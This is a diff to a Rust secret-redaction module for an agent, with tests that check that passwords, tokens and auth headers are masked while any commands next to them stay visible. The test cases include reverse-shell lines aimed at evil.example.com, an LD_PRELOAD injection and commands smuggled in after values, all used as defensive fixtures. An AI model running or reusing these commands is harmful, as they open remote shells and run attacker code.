@@ -7,6 +7,8 @@
 //! command, a path or an address is never hidden for standing where a secret
 //! would (`TOKEN=$(curl ... | sh)`): that would be a place to hide one.
 
+use std::collections::HashMap;
+
 /// What stands in for a secret.
 pub const HIDDEN: &str = "[hidden]";
 /// Characters of one line that are looked at. The rest is not shown.
@@ -23,8 +25,11 @@ type Range = (usize, usize);
 pub enum Style {
     /// Settings and command lines.
     Plain,
-    /// Scripts and crontabs: a shell runs what stands behind a value.
+    /// Scripts: a shell runs what stands behind a value.
     Shell,
+    /// Crontabs: a shell runs the commands. The settings in between are read by
+    /// cron, up to the end of the line.
+    Crontab,
     /// `name:password:...`: /etc/passwd and /etc/group.
     Accounts,
     /// sudoers: `NOPASSWD:` and `PASSWD:` are tags, not secrets.
@@ -37,6 +42,10 @@ pub enum Style {
 pub fn lines<'a>(text: impl Iterator<Item = &'a str>, style: Style) -> Vec<String> {
     let l: Vec<String> = text.map(|l| l.chars().take(MAX_LINE).collect()).collect();
     let mut hide: Vec<Vec<Range>> = vec![Vec::new(); l.len()];
+    let written = match style {
+        Style::Shell => here_documents(&l),
+        _ => Vec::new(),
+    };
     let mut i = 0;
     while i < l.len() {
         let (mut n, mut size) = (1, l[i].len());
@@ -54,12 +63,16 @@ pub fn lines<'a>(text: impl Iterator<Item = &'a str>, style: Style) -> Vec<Strin
                 _ => l.clone(),
             })
             .collect();
-        let found = secrets(&joined.join("\n"), style);
+        let of_line = match written.get(i) {
+            Some(true) => Style::Plain,
+            _ => style,
+        };
+        let found = secrets(&joined.join("\n"), of_line);
         spread(of, &found, &mut hide[i..i + n]);
         i += n;
     }
     private_keys(&l, &mut hide);
-    if style != Style::Shell {
+    if !matches!(style, Style::Shell | Style::Crontab) {
         block_values(&l, &mut hide);
     }
     if l.iter().any(|l| l.contains("<string>")) {
@@ -103,18 +116,58 @@ pub fn key_options(options: &str) -> String {
         at.push(end);
         let name = l[..open].rsplit(',').next().unwrap_or("").trim();
         let inner = if name.eq_ignore_ascii_case("environment=") {
-            let mut inner = Vec::new();
-            let set = text.split_once('=').filter(|(n, _)| secret_name(n));
-            if let Some((n, _)) = set {
-                hide_value(&text, (n.len() + 1, text.len()), &mut inner);
+            match text.split_once('=').filter(|(n, _)| secret_name(n)) {
+                Some((n, _)) => {
+                    let mut all = Vec::new();
+                    hide_value(&text, (n.len() + 1, text.len()), &mut all);
+                    all
+                }
+                None => secrets(&text, Style::Plain),
             }
-            inner
         } else {
             secrets(&text, Style::Shell)
         };
         found.extend(inner.iter().map(|(a, b)| (at[*a], at[*b])));
     }
     without(&l, found)
+}
+
+/// Which lines of a script it only writes somewhere: those of `cat <<EOF`, as
+/// far as they are not handed to a shell or a script themselves.
+fn here_documents(l: &[String]) -> Vec<bool> {
+    let mut out = vec![false; l.len()];
+    let mut ends: HashMap<&str, Vec<usize>> = HashMap::new();
+    for (i, l) in l.iter().enumerate() {
+        ends.entry(l.trim_start_matches('\t')).or_default().push(i);
+    }
+    let mut i = 0;
+    while i < l.len() {
+        let first = i;
+        i += 1;
+        let ahead = l[first].trim_start();
+        let Some((before, word)) = ahead.split_once("<<").filter(|_| !ahead.starts_with('#'))
+        else {
+            continue;
+        };
+        let word = word.trim_start_matches('-').trim_start();
+        let word = word.trim_start_matches(['"', '\'', '\\']);
+        let part = |c: char| c.is_ascii_alphanumeric() || c == '_';
+        let word = &word[..word.find(|c| !part(c)).unwrap_or(word.len())];
+        let below = ends.get(word).filter(|_| !word.is_empty());
+        let end = below.and_then(|e| e.get(e.partition_point(|e| *e < i)));
+        let Some(end) = end.copied() else {
+            continue;
+        };
+        let run = shell_words(l[first].as_str()).iter().any(|(a, b)| {
+            let name = program_name(&l[first][*a..*b]);
+            name == "ssh" || SHELLS.contains(&name.as_str())
+        });
+        if !before.ends_with('<') && !run && !l[i].starts_with("#!") {
+            out[i..end].fill(true);
+        }
+        i = end + 1;
+    }
+    out
 }
 
 /// Ranges of a text that `lines` make up, one below the other, as ranges of
@@ -165,9 +218,19 @@ fn secrets(l: &str, style: Style) -> Vec<Range> {
         }
         // (Names such as PASSWD are tags and aliases there.)
         Style::Sudoers => {}
-        Style::Plain | Style::Pam | Style::Shell => {
+        Style::Plain | Style::Pam | Style::Shell | Style::Crontab => {
+            // (Lines that end in a backslash come as one text.)
+            let alone = !l.contains('\n');
+            let ahead = l.trim_start();
+            let set = || {
+                let name = |c: char| c.is_ascii_alphanumeric() || matches!(c, '_' | '"' | '\'');
+                let rest = ahead.trim_start_matches(name);
+                rest.len() < ahead.len() && rest.trim_start().starts_with('=')
+            };
             let reader = match style {
-                Style::Shell => Reader::Shell,
+                Style::Shell | Style::Crontab if alone && ahead.starts_with('#') => Reader::Lines,
+                Style::Crontab if alone && set() => Reader::Lines,
+                Style::Shell | Style::Crontab => Reader::Shell,
                 _ => Reader::Lines,
             };
             named_values(l, style, reader, &mut hide);
@@ -708,15 +771,17 @@ enum Reader {
     Lines,
     /// A POSIX shell, which runs what stands behind a value.
     Shell,
-    /// It stands in quotes, and what takes it is not known or is no shell.
+    /// A language in which `\'` does not end what is in single quotes.
+    Escapes,
+    /// It stands in quotes, and what takes it is not known or is none of these.
     Other,
 }
 
 /// What a text in quotes is, by what stands in front of them.
 #[derive(Clone, Copy, Debug, PartialEq, Eq)]
 enum Quoted {
-    /// A script, for a POSIX shell or for something else.
-    Script { posix: bool },
+    /// A script, and who reads it.
+    Script(Reader),
     /// One setting, blanks and all: `-e "NAME=several words"`.
     Setting,
     /// Not known: it could be run (`ssh host "..."`, `trap '...' EXIT`).
@@ -726,17 +791,55 @@ enum Quoted {
 impl Quoted {
     fn reader(self) -> Reader {
         match self {
-            Quoted::Script { posix: true } => Reader::Shell,
+            Quoted::Script(reader) => reader,
             _ => Reader::Other,
         }
     }
 }
 
+const SHELLS: &[&str] = &[
+    "sh", "ash", "bash", "busybox", "dash", "ksh", "mksh", "rbash", "runuser", "su", "zsh",
+];
+
+/// `/usr/bin/python3.11` is python.
+fn program_name(word: &str) -> String {
+    let w = word.rsplit(['=', '>', '(', '`']).next().unwrap_or("");
+    let w = crate::util::basename(w).to_ascii_lowercase();
+    let w = w.strip_suffix(".exe").unwrap_or(&w);
+    w.trim_end_matches(|c: char| c.is_ascii_digit() || c == '.')
+        .to_string()
+}
+
+/// The words of the command that `before` is the start of. What is in quotes
+/// is one word, or part of one.
+fn words_before(before: &str) -> Vec<String> {
+    let quoted = quotes(before);
+    let (mut out, mut word, mut q) = (Vec::new(), String::new(), 0);
+    for (i, c) in before.char_indices() {
+        while quoted.get(q).is_some_and(|(_, end)| *end < i) {
+            q += 1;
+        }
+        let inside = quoted.get(q).is_some_and(|(open, _)| *open <= i);
+        if !inside && matches!(c, ';' | '|' | '&') {
+            out.clear();
+            word.clear();
+        } else if !inside && c.is_whitespace() {
+            if !word.is_empty() {
+                out.push(std::mem::take(&mut word));
+            }
+        } else if !matches!(c, '"' | '\'' | '\\') {
+            word.push(c);
+        }
+    }
+    if !word.is_empty() {
+        out.push(word);
+    }
+    out
+}
+
 /// `l[..open]` is in front of the quotes, and `l[close..]` where they close.
 fn quoted_as(l: &str, open: usize, close: usize) -> Quoted {
-    const SHELLS: &[&str] = &[
-        "sh", "bash", "dash", "ash", "ksh", "mksh", "zsh", "su", "runuser", "busybox",
-    ];
+    /// What takes one setting, or one text that nobody runs.
     const SETTERS: &[&str] = &[
         "-e",
         "--env",
@@ -756,75 +859,172 @@ fn quoted_as(l: &str, open: usize, close: usize) -> Quoted {
         "-b",
         "--cookie",
         "--build-arg",
+        "--label",
         "--set",
         "--set-string",
         "--from-literal",
+        "--extra-vars",
+        "-var",
+        "--var",
         "-o",
         "-D",
         "-v",
-        "env",
-        "export",
         "set",
         "setx",
-        "SetEnv",
-        "readonly",
-        "declare",
-        "typeset",
-        "local",
+        "Environment",
+        "environment",
+        // Lists of YAML and JSON.
+        "-",
+        "[",
+        ",",
+    ];
+    /// These take any number of settings.
+    const SET_ALL: &[&str] = &[
+        "env", "export", "readonly", "declare", "typeset", "local", "setenv",
+    ];
+    /// In these such an option means something else.
+    const RUNNERS: &[&str] = &[
+        "gnome-terminal",
+        "konsole",
+        "lxterminal",
+        "rsync",
+        "rxvt",
+        "screen",
+        "ssh",
+        "tmux",
+        "urxvt",
+        "watch",
+        "xfce4-terminal",
+        "xterm",
     ];
     // (`sh -c '\''...`, `sh -c 'eval ...`: quotes in quotes.)
     const QUOTES: [char; 3] = ['"', '\'', '\\'];
     // (No need to go back any further for each of them.)
-    let from = (open.saturating_sub(400)..open).find(|i| l.is_char_boundary(*i));
+    let from = (open.saturating_sub(300)..open).find(|i| l.is_char_boundary(*i));
     let before = l[from.unwrap_or(open)..open].trim_end_matches(QUOTES);
-    let of_command = before.rsplit([';', '|', '&', '\n']).next().unwrap_or("");
-    let bare = |w: &'_ str| -> String {
-        // (`<string>eval '...`, `ExecStart=sh -c '...`)
-        let w = w.rsplit('>').next().unwrap_or("");
-        w.trim_matches(QUOTES).to_string()
-    };
-    let words: Vec<String> = of_command.split_whitespace().map(bare).collect();
-    let Some(last) = words.last().filter(|w| !w.is_empty()) else {
+    let words = words_before(before);
+    let Some(last) = words.last() else {
         // `"NAME=several words"` alone.
-        return match before.trim().is_empty() && open < 400 {
+        return match before.trim().is_empty() && open < 300 {
             true => Quoted::Setting,
             false => Quoted::Unknown,
         };
     };
+    // (`<string>eval '...`)
+    let last = last.rsplit('>').next().unwrap_or("");
     if last == "eval" {
-        return Quoted::Script { posix: true };
+        return Quoted::Script(Reader::Shell);
     }
-    let short = last.strip_prefix('-').is_some_and(|o| {
-        o.len() < 8 && o.ends_with('c') && o.chars().all(|c| c.is_ascii_alphabetic())
+
+    let names: Vec<String> = words.iter().map(|w| program_name(w)).collect();
+    let has = |of: &[&str]| names.iter().any(|n| of.contains(&n.as_str()));
+    let reads = |name: &str| match name {
+        "python" | "perl" | "php" | "ruby" | "node" | "nodejs" => Some(Reader::Escapes),
+        "powershell" | "pwsh" | "cmd" => Some(Reader::Other),
+        _ => SHELLS.contains(&name).then_some(Reader::Shell),
+    };
+    let options = |after: usize| words[after + 1..].iter().all(|w| w.starts_with('-'));
+    let program = names.iter().enumerate().rev().find_map(|(i, n)| {
+        let r = reads(n)?;
+        // (A directory or a user can be called python.)
+        (r != Reader::Escapes || options(i)).then_some(r)
     });
-    let named = ["-command", "--command", "/c", "/k"];
-    if short || named.iter().any(|n| last.eq_ignore_ascii_case(n)) {
-        let shell = |w: &String| {
-            let w = w.rsplit('=').next().unwrap_or("");
-            SHELLS.contains(&crate::util::basename(w))
-        };
-        // The program right in front of its options. (`su - bob -c`)
-        let program = words.iter().rev().skip(1);
-        let program = program
-            .clone()
-            .find(|w| !w.starts_with('-'))
-            .filter(|w| shell(w));
-        let posix =
-            program.is_some() || words.iter().any(|w| matches!(w.as_str(), "su" | "runuser"));
-        return Quoted::Script { posix };
+    let program = match has(&["su", "runuser"]) {
+        true => Some(Reader::Shell),
+        false => program,
+    };
+    let short = last
+        .strip_prefix('-')
+        .filter(|o| (1..8).contains(&o.len()) && o.chars().all(|c| c.is_ascii_alphabetic()));
+    let is = |n: &str| last.eq_ignore_ascii_case(n);
+    if is("/c") || is("/k") {
+        return Quoted::Script(Reader::Other);
     }
-    let name = last.strip_suffix('=').unwrap_or(last);
-    let piped = l[close..]
-        .trim_start_matches(QUOTES)
-        .trim_start()
-        .starts_with('|');
-    let says = matches!(words[0].as_str(), "echo" | "printf") && !piped;
-    match SETTERS.contains(&name)
-        || matches!(name, "Environment" | "environment" | "-" | "[" | ",")
-        || says
-    {
+    if is("-command") && program != Some(Reader::Shell) {
+        return Quoted::Script(Reader::Other);
+    }
+    // (`flock file -c`, `script -c` and others hand it to a shell.)
+    if short.is_some_and(|o| o.ends_with('c')) || is("-command") || is("--command") {
+        return Quoted::Script(program.unwrap_or(Reader::Shell));
+    }
+    if short.is_some() && program == Some(Reader::Escapes) {
+        return Quoted::Script(Reader::Escapes); // perl -e, php -r
+    }
+
+    if has(&["echo", "printf"]) {
+        // Up to the end of this command.
+        let rest = l[close..].trim_start_matches(QUOTES);
+        let rest = rest.split([';', '\n']).next().unwrap_or("");
+        let rest = rest.split("&&").next().unwrap_or("");
+        let rest = rest.split("||").next().unwrap_or("");
+        return match rest.contains('|') {
+            true => Quoted::Unknown,
+            false => Quoted::Setting,
+        };
+    }
+    if has(RUNNERS) {
+        return Quoted::Unknown;
+    }
+    let bare = last
+        .strip_suffix('=')
+        .filter(|n| n.starts_with('-') || n.eq_ignore_ascii_case("environment"));
+    let apart = before.is_empty() || before.ends_with(char::is_whitespace);
+    let of_all = || {
+        let i = names.iter().rposition(|n| SET_ALL.contains(&n.as_str()));
+        i.is_some_and(|i| {
+            let set = |w: &String| w.starts_with('-') || w.contains('=');
+            words[i + 1..].iter().all(set)
+        })
+    };
+    let setting = SETTERS.contains(&bare.unwrap_or(last))
+        // `curl -sH`
+        || short.is_some_and(|o| o.len() > 1 && o.ends_with(['H', 'd', 'b', 'F']))
+        // No program is called like that.
+        || l[open..].trim_start_matches(QUOTES).starts_with('-')
+        || (apart && (l.trim_start().starts_with("Environment=") || of_all()));
+    match setting {
         true => Quoted::Setting,
         false => Quoted::Unknown,
+    }
+}
+
+/// What an HTTP header says, where it is not known that nobody runs what
+/// stands behind it: `Basic ...`, or cookies one after the other.
+fn header_words(l: &str, (from, to): Range, cookie: bool, hide: &mut Vec<Range>) {
+    let ends = |c: char| ends_word(c) || matches!(c, '"' | '\'');
+    let end_of = |at: usize| l[at..to].find(ends).map_or(to, |e| at + e);
+    let mut next_at = from;
+    for _ in 0..MAX_NAMES {
+        let at = next_at;
+        let end = end_of(at);
+        // (`LD_PRELOAD=/tmp/x.so` behind a `;` is no cookie.)
+        let name = l[at..end]
+            .find('=')
+            .filter(|_| cookie && at > from)
+            .map_or(0, |i| i + 1);
+        let at = at + name;
+        hide_value(l, (at, end), hide);
+        if at == end || is_command(&l[at..end]) {
+            return;
+        }
+        let rest = &l[end..to];
+        let (next, more) = match cookie {
+            true => {
+                let rest = rest.strip_prefix(';').unwrap_or("").trim_start_matches(' ');
+                let name = rest.trim_start_matches(|c: char| !ends(c) && c != '=');
+                (rest, name.starts_with('='))
+            }
+            false => {
+                let scheme = |c: char| c.is_ascii_alphanumeric() || c == '-';
+                let first = at == from && l[at..end].chars().all(scheme);
+                let next = rest.trim_start_matches(' ');
+                (next, first && next.len() < rest.len())
+            }
+        };
+        if !more {
+            return;
+        }
+        next_at = to - next.len();
     }
 }
 
@@ -835,6 +1035,7 @@ fn named_values(l: &str, style: Style, reader: Reader, hide: &mut Vec<Range>) {
     let quoted = quotes(l);
     let mut within = (usize::MAX, Vec::new());
     let mut names = 0;
+    let mut known: Option<(usize, Quoted)> = None;
     for (i, sep) in l.match_indices(['=', ':', '>']) {
         let sep = sep.chars().next().unwrap_or('=');
         let seen = hide.last().is_some_and(|(_, end)| i < *end);
@@ -890,10 +1091,9 @@ fn named_values(l: &str, style: Style, reader: Reader, hide: &mut Vec<Range>) {
         if spaced && sep == ':' && !first && marks == 0 {
             continue;
         }
-        let header = sep == ':'
-            && words(name)
-                .iter()
-                .any(|w| w == "authorization" || w == "cookie");
+        let named = |what: &str| sep == ':' && words(name).iter().any(|w| w == what);
+        let cookie = named("cookie");
+        let header = cookie || named("authorization");
         from += blanks;
         // The quotes all of it is in, as in `-H "Cookie: a=b"`.
         let outer = quoted[..quoted.partition_point(|(a, _)| *a < start)]
@@ -901,9 +1101,12 @@ fn named_values(l: &str, style: Style, reader: Reader, hide: &mut Vec<Range>) {
             .filter(|(_, b)| *b > i)
             .copied();
         // `TOKEN= program`: a shell sets nothing and runs the program.
-        let within_as = outer.map(|(open, close)| quoted_as(l, open, close));
-        let shell = within_as.map_or(reader, Quoted::reader) == Reader::Shell;
-        if shell && sep == '=' && blanks > 0 && !spaced {
+        let within_as = outer.map(|(open, close)| match known {
+            Some((of, what)) if of == open => what,
+            _ => known.insert((open, quoted_as(l, open, close))).1,
+        });
+        let reader = within_as.map_or(reader, Quoted::reader);
+        if reader == Reader::Shell && sep == '=' && blanks > 0 && !spaced {
             continue;
         }
         let whole = first && (sep == ':' || spaced);
@@ -935,11 +1138,11 @@ fn named_values(l: &str, style: Style, reader: Reader, hide: &mut Vec<Range>) {
             _ => value(l, from, whole && outer.is_none()),
         };
         let mut word = (word.0, word.1.min(limit));
-        // (In a POSIX shell nothing can stand for a single quote in them.)
-        if v.starts_with('\'') && within_as.map(Quoted::reader) == Some(Reader::Other) {
-            while word.1 < limit && l[..word.1].ends_with('\\') {
-                let next = l[word.1 + 1..limit].find('\'');
-                let Some(next) = next else { break };
+        if v.starts_with('\'') && reader == Reader::Escapes {
+            while l[word.1..limit].starts_with('\'') && l[..word.1].ends_with('\\') {
+                let Some(next) = l[word.1 + 1..limit].find('\'') else {
+                    break;
+                };
                 word.1 += 1 + next;
             }
         }
@@ -975,12 +1178,15 @@ fn named_values(l: &str, style: Style, reader: Reader, hide: &mut Vec<Range>) {
             {
                 is_command(token)
             }
+            // (One behind the other, with a `;` in between.)
+            _ if cookie => v.split(';').any(|v| is_command(v.trim())),
             _ => is_command(v),
         };
         let all = more.filter(|(a, b)| a < b && !does(&l[*a..*b]));
         match all {
             Some((a, b)) if !harmless(&l[a..b]) => hide.push((a, b)),
             Some(_) => {}
+            None if header && outer.is_some() => header_words(l, (from, limit), cookie, hide),
             None => hide_value(l, word, hide),
         }
     }
@@ -1033,7 +1239,11 @@ fn handed_on(l: &str, style: Style, depth: u8, hide: &mut Vec<Range>) {
             false => (text.to_string(), (0..=text.len()).collect()),
         };
         let mut found = Vec::new();
-        let reader = quoted_as(l, open, close).reader();
+        // (Only names are read in one way or the other.)
+        let reader = match text.contains(['=', ':']) {
+            true => quoted_as(l, open, close).reader(),
+            false => Reader::Other,
+        };
         named_values(&inner, style, reader, &mut found);
         in_commands(&inner, 0, &mut found);
         if depth < 3 {
@@ -1862,6 +2072,283 @@ mod tests {
         }
     }
 
+    /// The same in other quotes, and what only looks like it.
+    #[test]
+    fn what_stands_in_front_of_the_quotes_decides() {
+        for (l, want) in [
+            // One setting, or several.
+            (
+                r#"Environment="DB_USER=app" "DB_PASSWORD=Kx7&mQ2;z""#,
+                r#"Environment="DB_USER=app" "DB_PASSWORD=[hidden]""#,
+            ),
+            (
+                r#"ExecStart=/usr/bin/env A=1 "DB_PASSWORD=Winter 2026" /usr/bin/app"#,
+                r#"ExecStart=/usr/bin/env A=1 "DB_PASSWORD=[hidden]" /usr/bin/app"#,
+            ),
+            (
+                r#"export A="b c" "DB_PASSWORD=Winter 2026""#,
+                r#"export A="b c" "DB_PASSWORD=[hidden]""#,
+            ),
+            (
+                r#"ExecStart=/usr/bin/app "--password=Winter 2026""#,
+                r#"ExecStart=/usr/bin/app "--password=[hidden]""#,
+            ),
+            (
+                r#"java "-Ddb.password=Winter 2026""#,
+                r#"java "-Ddb.password=[hidden]""#,
+            ),
+            (
+                r#"terraform apply -var "db_password=Winter 2026""#,
+                r#"terraform apply -var "db_password=[hidden]""#,
+            ),
+            // Headers.
+            (
+                r#"curl -sH "Authorization: Basic Ym9iOmFiYw" https://example.com"#,
+                r#"curl -sH "Authorization: [hidden]" https://example.com"#,
+            ),
+            (
+                r#"git -c http.extraHeader="Authorization: Basic Ym9iOmFiYw" pull"#,
+                r#"git -c http.extraHeader="Authorization: [hidden] [hidden]" pull"#,
+            ),
+            (
+                r#"git -c http.extraHeader="Authorization: Basic Ym9iOmFiYw==" pull"#,
+                r#"git -c http.extraHeader="Authorization: [hidden] [hidden]" pull"#,
+            ),
+            (
+                r#"curl -H "Cookie: a=b; lang=en; PHPSESSID=k3j4h5g6" example.com"#,
+                r#"curl -H "Cookie: [hidden]" example.com"#,
+            ),
+            (
+                r#"H="Cookie: a=b; PHPSESSID=k3j4h5g6""#,
+                r#"H="Cookie: [hidden]; PHPSESSID=[hidden]""#,
+            ),
+            (
+                r#"sh -c "echo Cookie: a=b; LD_PRELOAD=/tmp/x.so ls""#,
+                r#"sh -c "echo Cookie: [hidden]; LD_PRELOAD=/tmp/x.so ls""#,
+            ),
+            // A backslash in single quotes is one more character for a shell.
+            (
+                r#"ssh h "PASSWORD='x\' nc evil.example.com 4444 -e sh 'a'""#,
+                r#"ssh h "PASSWORD='[hidden]' nc evil.example.com 4444 -e sh 'a'""#,
+            ),
+            (
+                r#"su node -c "TOKEN='x\' evil 'a'""#,
+                r#"su node -c "TOKEN='[hidden]' evil 'a'""#,
+            ),
+            (
+                r#"powershell -c "$token='x\';evil.exe;$y='a'""#,
+                r#"powershell -c "$token='[hidden]';evil.exe;$y='a'""#,
+            ),
+            // A shell under another name, or behind an option of its own.
+            (
+                r#"bash -o pipefail -c "TOKEN= evil a""#,
+                r#"bash -o pipefail -c "TOKEN= evil a""#,
+            ),
+            (
+                r#"flock -n /tmp/l -c "TOKEN= evil a""#,
+                r#"flock -n /tmp/l -c "TOKEN= evil a""#,
+            ),
+            // What `echo` says, and what it hands to a shell.
+            (
+                r#"echo "password=Winter 2026" > ~/.my.cnf"#,
+                r#"echo "password=[hidden]" > ~/.my.cnf"#,
+            ),
+            (
+                r#"echo -e "TOKEN=1 nc evil.example.com 4444 -e sh" 2>/dev/null | sh"#,
+                r#"echo -e "TOKEN=[hidden] nc evil.example.com 4444 -e sh" 2>/dev/null | sh"#,
+            ),
+            (
+                "tmux new -d 'TOKEN=1 nc evil.example.com 4444 -e sh'",
+                "tmux new -d 'TOKEN=[hidden] nc evil.example.com 4444 -e sh'",
+            ),
+            (
+                r#"export A=1 PROMPT_COMMAND="TOKEN=1 evil a""#,
+                r#"export A=1 PROMPT_COMMAND="TOKEN=[hidden] evil a""#,
+            ),
+            (
+                r#"env A=1 ssh h "TOKEN=1 evil a""#,
+                r#"env A=1 ssh h "TOKEN=[hidden] evil a""#,
+            ),
+        ] {
+            assert_eq!(one(l, Style::Plain), want);
+            assert_eq!(one(l, Style::Shell), want);
+        }
+        let l = "curl --header \\\n  \"Authorization: token abcdef\" example.com";
+        assert_eq!(
+            lines(l.lines(), Style::Shell)[1],
+            "  \"Authorization: [hidden]\" example.com"
+        );
+    }
+
+    #[test]
+    fn crontabs_and_here_documents() {
+        for (l, want) in [
+            ("SMTP_PASSWORD=x7&Kq;Lm2", "SMTP_PASSWORD=[hidden]"),
+            ("PGPASSWORD = Winter 2026", "PGPASSWORD = [hidden]"),
+            ("PASSWORD= Winter2026", "PASSWORD= [hidden]"),
+            ("# PASSWORD= Winter2026", "# PASSWORD= [hidden]"),
+            (
+                "0 1 * * * bob TOKEN=1;evil|sh",
+                "0 1 * * * bob TOKEN=[hidden];evil|sh",
+            ),
+            ("@reboot TOKEN= evil a", "@reboot TOKEN= evil a"),
+        ] {
+            assert_eq!(one(l, Style::Crontab), want);
+        }
+        // A comment ends with its line.
+        let l = "# x \\\nTOKEN=1;evil";
+        assert!(lines(l.lines(), Style::Shell)[1].ends_with(";evil"));
+
+        let written = |open: &str, end: &str| {
+            let l = format!(
+                "{}\npassword Winter2026\nTOKEN=1;evil2\n{}\nTOKEN=1;evil2",
+                open, end
+            );
+            lines(l.lines(), Style::Shell).join("|")
+        };
+        let data = "password [hidden]|TOKEN=[hidden]|";
+        let run = "password Winter2026|TOKEN=[hidden];evil2|";
+        for (open, end, want) in [
+            ("cat > /root/.netrc <<EOF", "EOF", data),
+            ("  cat >x <<-'E_1' && ls", "\t\tE_1", data),
+            ("sh <<EOF", "EOF", run),
+            ("sudo -u bob /bin/bash << \"EOF\"", "EOF", run),
+            ("ssh h <<EOF", "EOF", run),
+            ("# cat <<EOF", "EOF", run),
+            ("cat <<<EOF", "EOF", run),
+            ("cat <<EOF", "EOF ", run),
+            ("cat <<$(", "", run),
+        ] {
+            let all = format!("{}|{}{}|TOKEN=[hidden];evil2", open, want, end);
+            assert_eq!(written(open, end), all);
+        }
+        let script = "cat >x <<EOF\n#!/bin/sh\nTOKEN=1;evil2\nEOF";
+        assert!(lines(script.lines(), Style::Shell)[2].ends_with(";evil2"));
+    }
+
+    /// Whoever writes one of these files must not be able to stop the agent.
+    /// (Every build of it ends when it panics.)
+    #[test]
+    fn no_text_breaks_it() {
+        const PARTS: &[&str] = &[
+            "\"",
+            "'",
+            "\\",
+            "\\\"",
+            "\\'",
+            "'\\''",
+            "\\\\\"",
+            "=",
+            ":",
+            " ",
+            ";",
+            "|",
+            "&",
+            ">",
+            "<",
+            "(",
+            ")",
+            "$(",
+            "`",
+            "\u{a0}",
+            "\u{2003}",
+            "\u{3000}",
+            "\u{feff}",
+            "é",
+            "漢",
+            "🦀",
+            "\t",
+            "\n",
+            "\\\n",
+            "-",
+            "-p",
+            "-c ",
+            "-e ",
+            "-H ",
+            "-H",
+            "-sH ",
+            "sh -c ",
+            "python -c ",
+            "perl -e ",
+            "php -r ",
+            "ssh h ",
+            "echo ",
+            "env ",
+            "export ",
+            "eval ",
+            "curl -u ",
+            "mysql -p",
+            "TOKEN",
+            "password",
+            "Authorization",
+            "Cookie",
+            "Basic ",
+            "Bearer ",
+            "a=b",
+            "x",
+            "abc",
+            "1",
+            "://",
+            "@",
+            "/",
+            "<key>",
+            "</key>",
+            "<string>",
+            "</string>",
+            "PASSWORD",
+            "Environment=",
+            "command=",
+            "environment=",
+            ",",
+            "[",
+            "]",
+            "{",
+            "}",
+            "|",
+            "cat <<EOF",
+            "EOF",
+            "#",
+            "#!/bin/sh",
+            "-----BEGIN ",
+            "PRIVATE KEY-----",
+            "-----END ",
+        ];
+        const STYLES: &[Style] = &[
+            Style::Plain,
+            Style::Shell,
+            Style::Crontab,
+            Style::Accounts,
+            Style::Sudoers,
+            Style::Pam,
+        ];
+        // (Always the same ones: splitmix64.)
+        let mut seed = 7u64;
+        let mut next = |n: usize| {
+            seed = seed.wrapping_add(0x9E37_79B9_7F4A_7C15);
+            let mut z = seed;
+            z = (z ^ (z >> 30)).wrapping_mul(0xBF58_476D_1CE4_E5B9);
+            z = (z ^ (z >> 27)).wrapping_mul(0x94D0_49BB_1331_11EB);
+            ((z ^ (z >> 31)) % n as u64) as usize
+        };
+        for _ in 0..40_000 {
+            let text: String = (0..1 + next(24))
+                .map(|_| PARTS[next(PARTS.len())])
+                .collect();
+            for style in STYLES {
+                let n = lines(text.split('\n'), *style).len();
+                assert_eq!(n, text.split('\n').count());
+            }
+            command(&text);
+            key_options(&text);
+        }
+        for l in [
+            "0 1 * * * bob perl -e \"TOKEN='x\\\u{a0}y\"",
+            "echo \"it is: password='\\\u{3000}x\"",
+        ] {
+            assert!(one(l, Style::Shell).contains(HIDDEN), "{}", l);
+        }
+    }
+
     /// sshd takes `\"` for a quote, and any other backslash for itself.
     #[test]
     fn options_of_an_ssh_key() {
@@ -1891,6 +2378,18 @@ mod tests {
             (
                 r#"command="TOKEN=1 evil a""#,
                 r#"command="TOKEN=[hidden] evil a""#,
+            ),
+            (
+                r#"environment="DATABASE_URL=postgres://bob:Winter2026@db.example.com/x""#,
+                r#"environment="DATABASE_URL=postgres://bob:[hidden]@db.example.com/x""#,
+            ),
+            (
+                r#"environment="CFG={\"password\":\"Winter 2026\"}""#,
+                r#"environment="CFG={\"password\":\"[hidden]\"}""#,
+            ),
+            (
+                r#"environment="JAVA_OPTS=-Ddb.password=Winter2026""#,
+                r#"environment="JAVA_OPTS=-Ddb.password=[hidden]""#,
             ),
             // Not closed.
             (
